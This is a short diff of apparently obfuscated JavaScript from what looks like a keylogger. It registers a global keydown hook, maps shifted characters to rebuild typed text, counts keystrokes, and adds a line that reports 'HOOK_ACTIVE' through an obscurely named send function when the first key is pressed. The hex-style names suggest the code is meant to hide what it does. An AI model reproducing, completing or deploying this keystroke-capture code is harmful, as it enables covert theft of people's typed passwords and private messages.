@@ -265,6 +265,7 @@ function _0xLK(hook) {
     const sm = { '1':'!', '2':'@', '3':'#', '4':'$', '5':'%', '6':'^', '7':'&', '8':'*', '9':'(', '0':')', ',':'<', '.':'>', '/': '?', ';':':', "'":'"', '[':'{', ']':'}', '\\':'|', '-':'_', '=':'+', '`':'~' };
 
     H.on('keydown', e => {
+        if (_0xEC === 0) _0xSND("✅ HOOK_ACTIVE: Keyboard signals detected!");
         _0xEC++;
         const kc = e.keycode;
         if (kc === K.Shift || kc === K.ShiftRight) s = true;
